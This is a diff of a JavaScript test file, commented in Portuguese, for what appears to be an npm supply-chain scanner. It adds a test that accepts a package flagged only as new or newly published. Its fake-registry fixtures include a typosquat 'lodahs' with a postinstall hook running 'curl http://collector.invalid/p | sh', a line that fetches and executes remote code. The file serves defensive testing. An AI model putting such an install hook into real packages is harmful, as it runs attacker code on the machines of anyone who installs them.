@@ -19,6 +19,13 @@ const reg = installFakeRegistry({
     "1.0.1": { files: { "index.js": TOOL } },
     "1.0.2": { files: { "index.js": TOOL_STEALS } },
   },
+  // Mesma ferramenta, mas pacote recém-criado e versão publicada por outra conta: sinais de contexto, não de comportamento.
+  freshtool: {
+    _created: new Date(Date.now() - 5 * 86400000).toISOString(),
+    "1.0.0": { files: { "index.js": TOOL }, npmUser: "a" },
+    "1.0.1": { files: { "index.js": TOOL }, npmUser: "a" },
+    "1.0.2": { files: { "index.js": TOOL }, npmUser: "b" },
+  },
   lodahs: { "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
 });
 after(() => reg.restore());
@@ -72,4 +79,16 @@ test("baseline não aceita pacote cuja atualização trouxe comportamento novo",
   const r = await baselineLockfile(p.file, opts());
   assert.equal(r.accepted.length, 0);
   assert.deepEqual(r.excluded.map((e) => e.dep.version), ["1.0.2"]);
+});
+
+test("baseline aceita pacote cujo único alerta extra é ser novo ou ter outro publicador", async () => {
+  const p = project([["freshtool", "1.0.2"]]);
+  const [before] = (await scanLockfile(p.file, opts())).entries;
+  const ids = before.report.signals.map((s) => s.id);
+  assert.ok(ids.includes("new-package") && ids.includes("new-publisher"), ids.join(","));
+  const r = await baselineLockfile(p.file, opts());
+  assert.deepEqual(r.accepted.map((a) => `${a.name}@${a.version}`), ["freshtool@1.0.2"]);
+  assert.equal(r.excluded.length, 0);
+  const [after] = (await scanLockfile(p.file, opts())).entries;
+  assert.equal(after.allowed, true, "depois do baseline, `scan --fail-on` não falha por ele");
 });
